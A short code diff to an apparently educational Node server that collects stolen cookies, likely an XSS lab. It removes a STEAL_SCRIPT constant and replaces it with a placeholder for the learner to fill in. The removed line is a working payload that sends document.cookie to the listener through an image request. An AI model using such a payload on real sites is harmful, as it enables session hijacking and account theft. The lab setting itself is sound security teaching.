@@ -28,7 +28,7 @@ function log(kind, value, timestamp) {
   );
 }
 
-const STEAL_SCRIPT = `new Image().src='http://localhost:${PORT}/?cookie='+encodeURIComponent(document.cookie)`;
+const STEAL_SCRIPT = `....YOUR_SCRIPT_HERE....`;
 
 const server = http.createServer((req, res) => {
   const currentUrl = new URL(req.url, `http://localhost:${PORT}`);
